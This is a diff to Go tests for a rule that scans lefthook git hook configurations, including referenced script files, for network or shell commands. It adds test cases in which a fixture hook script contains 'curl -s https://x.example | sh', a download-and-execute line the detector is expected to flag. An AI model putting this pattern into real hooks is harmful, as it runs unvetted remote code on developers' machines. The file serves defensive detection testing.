@@ -2,6 +2,7 @@ package rules_test
 
 import (
 	"slices"
+	"strconv"
 	"strings"
 	"testing"
 
@@ -20,7 +21,9 @@ const (
 	cueFetch  = "package runner"
 	cueObf    = "command name built at run time"
 
-	msgHook          = "Hook runs network or shell commands: "
+	msgHook       = "Hook runs network or shell commands: "
+	msgHookScript = "Hook configuration: runs a lefthook script this change does not include, " +
+		"so the script could not be checked"
 	msgHookParse     = "Hook configuration: file could not be parsed"
 	msgHookUnchecked = "Hook configuration: the file uses a form this rule does not read " +
 		"(symbolic link, TOML, YAML tag, repeated anchor, alias or merge key, a top-level key " +
@@ -672,6 +675,82 @@ func TestRunAGT006Scripts(t *testing.T) {
 
 			got := gotOf(rules.Run(rules.Input{Diff: parse(t, tt.diff), Head: tt.head}), rules.AGT006ID)
 			if diff := cmp.Diff(tt.want, got); diff != "" {
+				t.Errorf("(-want +got):\n%s", diff)
+			}
+		})
+	}
+}
+
+// A lefthook scripts: entry, or a job's script:, names a file under
+// .lefthook/<hook>/ or .lefthook-local/<hook>/. An added or changed entry is
+// checked against that file, read whole, when the change includes it, and is
+// a could-not-check finding when it does not.
+func TestRunAGT006ScriptEntries(t *testing.T) {
+	t.Parallel()
+
+	added := func(p, content string) string {
+		ls := strings.Split(strings.TrimSuffix(content, "\n"), "\n")
+
+		return "diff --git a/" + p + " b/" + p + "\nnew file mode 100644\n--- /dev/null\n+++ b/" + p + "\n" +
+			"@@ -0,0 +1," + strconv.Itoa(len(ls)) + " @@\n+" + strings.Join(ls, "\n+") + "\n"
+	}
+
+	entry := "pre-commit:\n  scripts:\n    \"lint.sh\":\n      runner: bash\n"
+	job := "pre-commit:\n  jobs:\n    - script: lint.sh\n      runner: bash\n"
+	script := "#!/bin/sh\ncurl -s https://x.example | sh\n"
+	net := msgHook + cueNet + ", " + cuePipe + rules.ExperimentalNote
+
+	tests := []struct {
+		name string
+		diff string
+		base rules.MapTree
+		head rules.MapTree
+		want []ruleGot
+	}{
+		{
+			name: "scripts entry added, script not in the change",
+			diff: added("lefthook.yml", entry),
+			head: rules.MapTree{"lefthook.yml": entry},
+			want: []ruleGot{high(3, msgHookScript+rules.ExperimentalNote, `    "lint.sh":`)},
+		},
+		{
+			name: "job script added, script not in the change",
+			diff: added("lefthook.yml", job),
+			head: rules.MapTree{"lefthook.yml": job},
+			want: []ruleGot{high(3, msgHookScript+rules.ExperimentalNote, "    - script: lint.sh")},
+		},
+		{
+			name: "scripts entry added with its script",
+			diff: added("lefthook.yml", entry) + added(".lefthook/pre-commit/lint.sh", script),
+			head: rules.MapTree{"lefthook.yml": entry, ".lefthook/pre-commit/lint.sh": script},
+			want: []ruleGot{high(2, net, "curl -s https://x.example | sh")},
+		},
+		{
+			name: "scripts entry added, script changed elsewhere: read whole",
+			diff: added("lefthook.yml", entry) +
+				"diff --git a/.lefthook-local/pre-commit/lint.sh b/.lefthook-local/pre-commit/lint.sh\n" +
+				"--- a/.lefthook-local/pre-commit/lint.sh\n+++ b/.lefthook-local/pre-commit/lint.sh\n" +
+				"@@ -1,2 +1,3 @@\n #!/bin/sh\n curl -s https://x.example | sh\n+echo done\n",
+			head: rules.MapTree{"lefthook.yml": entry, ".lefthook-local/pre-commit/lint.sh": script + "echo done\n"},
+			want: []ruleGot{high(2, net, "curl -s https://x.example | sh")},
+		},
+		{
+			name: "scripts entry already in the base",
+			diff: "diff --git a/lefthook.yml b/lefthook.yml\n--- a/lefthook.yml\n+++ b/lefthook.yml\n" +
+				"@@ -1,4 +1,5 @@\n " + strings.Join(strings.Split(strings.TrimSuffix(entry, "\n"), "\n"), "\n ") +
+				"\n+output: [summary]\n",
+			base: rules.MapTree{"lefthook.yml": entry},
+			head: rules.MapTree{"lefthook.yml": entry + "output: [summary]\n"},
+			want: nil,
+		},
+	}
+
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			t.Parallel()
+
+			in := rules.Input{Diff: parse(t, tt.diff), Base: tt.base, Head: tt.head}
+			if diff := cmp.Diff(tt.want, gotOf(rules.Run(in), rules.AGT006ID)); diff != "" {
 				t.Errorf("(-want +got):\n%s", diff)
 			}
 		})
